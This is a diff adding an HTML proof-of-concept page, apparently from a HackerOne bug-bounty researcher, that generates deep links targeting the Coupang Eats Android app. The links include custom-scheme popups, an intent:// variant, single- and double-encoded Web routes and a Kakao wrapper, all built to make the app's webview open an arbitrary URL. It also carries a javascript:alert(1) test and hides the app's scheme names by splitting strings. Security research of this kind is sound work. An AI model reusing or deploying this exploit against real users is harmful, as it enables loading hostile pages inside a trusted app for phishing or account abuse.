@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="robots" content="noindex,nofollow">
+<title>links</title>
+<style>body{font:15px/1.5 sans-serif;margin:16px;word-break:break-all}a{display:block;margin:10px 0;padding:10px;background:#eef;border-radius:6px}input{width:100%;font-size:15px}</style>
+</head>
+<body>
+<h3>links</h3>
+<p>Security research (HackerOne researcher root_geek280). Tap one link on the test phone.</p>
+<label>target page (https): <input id="u"></label>
+<div id="links"></div>
+<script>
+(function () {
+  var inp = document.getElementById('u');
+  inp.value = new URLSearchParams(location.search).get('poc') || (location.origin + location.pathname.replace(/go\.html$/, 'index.html'));
+  function esc(s) { return s.replace(/&/g, '&amp;').replace(/</g, '&lt;').replace(/"/g, '&quot;'); }
+  var S1 = ['coupang', 'eats'].join(''), S2 = ['coupang', 'pay', 'eats'].join(''), PKG = ['com', 'coupang', 'mobile', 'eats'].join('.');
+  function render() {
+    var poc = inp.value.trim(), e1 = encodeURIComponent(poc), e2 = encodeURIComponent(e1);
+    var dA = S1 + '://Web?url=' + e1;
+    var items = [
+      ['E (primary): popup scheme', S2 + '://coupaypopupwebview?url=' + e1],
+      ['F: popup via intent://', 'intent://coupaypopupwebview?url=' + e1 + '#Intent;scheme=' + S2 + ';package=' + PKG + ';S.webview.url=' + e1 + ';end'],
+      ['A: Web route, encoded once (app already open)', dA],
+      ['B: Web route, encoded twice (app already open)', S1 + '://Web?url=' + e2],
+      ['G: kakao wrapper', 'kakaoe2b3d451cd23aa33c6f4b822bcb4688a://kakaolink?scheme=' + encodeURIComponent(dA)],
+      ['Positive control: first-party page must open and stay', S1 + '://Web?url=' + encodeURIComponent('https://web.' + S1 + '.com/')],
+      ['Negative control: javascript: must be refused', S1 + '://Web?url=' + encodeURIComponent('javascript:alert(1)')]
+    ];
+    document.getElementById('links').innerHTML = items.map(function (it) {
+      return '<a href="' + esc(it[1]) + '">' + esc(it[0]) + '<br><small>' + esc(it[1]) + '</small></a>';
+    }).join('');
+  }
+  inp.addEventListener('input', render); render();
+})();
+</script>
+</body>
+</html>
